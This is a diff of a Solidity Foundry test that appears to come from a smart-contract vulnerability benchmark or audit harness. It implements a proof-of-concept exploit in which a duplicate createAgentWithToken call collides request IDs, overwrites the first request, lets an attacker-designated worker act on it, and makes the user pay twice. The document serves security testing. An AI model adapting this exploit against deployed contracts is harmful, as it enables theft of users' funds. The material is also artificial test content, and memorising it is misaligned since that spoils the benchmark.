@@ -3,37 +3,52 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_205_L08_r1 is ExhibitHarness {
+    address internal constant USER = address(0xB0B);
+    address internal constant WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
+
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 10e18);
+        mockToken.mint(USER, 1000e18);
+        vm.prank(USER);
+        mockToken.approve(address(blueprint), type(uint256).max);
+    }
+
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_specific_timing", 1);
+        _setupPayment();
+        _victim(USER);
+        _attacker(WORKER);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
 
-        address user = address(0xBEEF);
-        address worker1 = address(0xCAFE);
-        address worker2 = address(0xBABE);
-        bytes32 pid = keccak256("dup-private-project");
-        string memory proposal = "base64Proposal";
-        string memory url1 = "https://one.example";
-        string memory url2 = "https://two.example";
+        bytes32 pid = keccak256("project");
+        string memory proposal = "proposal";
+        string memory url1 = "https://one";
+        string memory url2 = "https://two";
 
-        vm.prank(user);
-        bytes32 req1 = blueprint.createProjectIDAndPrivateDeploymentRequest(pid, proposal, worker1, url1);
+        vm.prank(USER);
+        bytes32 req1 = blueprint.createAgentWithToken(pid, proposal, address(0), url1, address(mockToken));
 
-        bool secondOk;
-        bytes32 req2;
-        vm.prank(user);
-        try blueprint.createProjectIDAndPrivateDeploymentRequest(pid, proposal, worker2, url2) returns (bytes32 r) {
-            secondOk = true;
-            req2 = r;
-        } catch {
-            secondOk = false;
-        }
+        vm.prank(USER);
+        (bool ok2, bytes memory ret) = address(blueprint).call(
+            abi.encodeWithSignature(
+                "createAgentWithToken(bytes32,string,address,string,address)",
+                pid, proposal, address(0), url2, address(mockToken)
+            )
+        );
+        assertTrue(ok2, "second create should succeed to overwrite request");
+        bytes32 req2 = abi.decode(ret, (bytes32));
+        assertEq(req1, req2, "requestID collision");
 
-        assertTrue(secondOk, "duplicate private deployment request reverted; no overwrite/loss");
-        assertEq(req2, req1, "hardcoded index 0 did not collide request IDs");
+        vm.prank(WORKER);
+        blueprint.submitDeploymentRequest(pid, req1);
 
-        // The second request overwrote the private worker, so worker1 can no longer finalize req1.
-        vm.prank(worker1);
-        vm.expectRevert();
-        blueprint.submitProofOfDeployment(pid, req1, "proof");
+        vm.prank(WORKER);
+        blueprint.updateWorkerDeploymentConfig(address(mockToken), pid, req1, "updated-config");
+
+        assertEq(mockToken.balanceOf(USER), 1000e18 - 200e18 - 10e18, "user paid twice plus update");
     }
 }
